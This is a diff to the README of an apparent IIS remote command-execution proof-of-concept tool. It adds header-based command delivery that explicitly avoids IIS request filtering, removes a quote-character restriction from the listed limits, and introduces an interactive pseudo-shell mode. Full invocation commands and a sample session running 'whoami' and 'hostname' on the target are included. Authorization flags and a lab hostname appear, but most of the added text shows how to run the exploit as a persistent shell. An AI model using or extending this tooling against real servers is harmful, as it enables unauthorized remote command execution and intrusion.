@@ -45,8 +45,8 @@ The validator intentionally enforces the following limits:
 - a second `--confirm-command-execution` flag before live `command` mode;
 - no redirect following;
 - no credentials in target URLs;
-- no user-supplied VB; command strings containing VB quote delimiters are
-  rejected;
+- no user-supplied VB; command strings are delivered in a request header, not
+  the URL path, so slashes and backslashes are safe;
 - at most eight explicit WinSxS candidates;
 - one request per unique candidate, stopping on the first confirmation;
 - exactly one component in `command` mode, preventing command retries across a
@@ -158,13 +158,64 @@ python3 Test-NemesIIS-PoC.py \
   https://iis-lab.example
 ```
 
-The response begins with `CMD:<nonce>:`. The command is percent-escaped, and the
-client enforces the 260-character injected-segment limit. Quote characters that
-could alter the generated VB string are rejected. Do not pass passwords, tokens,
-or other secrets: the command is embedded in the URL and can be logged.
+The response begins with `CMD:<nonce>:`. The command is delivered in a custom
+HTTP request header (`X-C`), not in the URL path. This avoids IIS request
+filtering on percent-encoded slashes and backslashes, so commands like
+`cmd.exe /c dir C:\inetpub\wwwroot` and flag arguments like `whoami /priv`
+work directly. Do not pass passwords, tokens, or other secrets: the command
+can appear in IIS logs, proxies, WAFs, and EDR telemetry.
 
 This mode has offline construction and parser coverage but has not yet been
 independently live-validated in the documented lab.
+
+## Interactive command shell
+
+The `--interactive` flag drops you into a persistent pseudo-shell on the target.
+Each line you type is validated, sent as a single HTTP request through the
+injection channel, and its captured stdout is printed back. The same safety
+gates and per-command checks apply to every iteration.
+
+```sh
+python3 Test-NemesIIS-PoC.py \
+  --confirm-authorized \
+  --confirm-command-execution \
+  --signal-mode command \
+  --interactive \
+  --winsxs-component 'EXACT_COMPONENT_NAME' \
+  https://iis-lab.example
+```
+
+Example session:
+
+```text
+NemesIIS interactive shell
+  target  : https://iis-lab.example
+  winsxs  : EXACT_COMPONENT_NAME
+  timeout : 10.0s
+
+Commands run through cmd.exe /c, so builtins like dir, type, and set work directly.
+Type exit to leave.
+
+nemesiis iis-lab.example > whoami
+iis apppool\defaultapppool
+  0.4s
+
+nemesiis iis-lab.example > hostname
+WIN-LAB01
+  0.3s
+
+nemesiis iis-lab.example > exit
+2 commands executed.
+```
+
+Commands typed at the prompt are automatically wrapped in `cmd.exe /c`, so
+Windows shell builtins (`dir`, `type`, `set`, `echo`) and shell operators
+(`|`, `&`, `>`) work directly. The one-shot `--command` mode does not wrap
+and calls executables through `WScript.Shell.Exec` directly.
+
+The interactive mode requires `--signal-mode command` and both confirmation
+flags. It cannot be combined with `--dry-run`, `--request-base64`, or an
+explicit `--command`.
 
 ## Results and exit codes
 
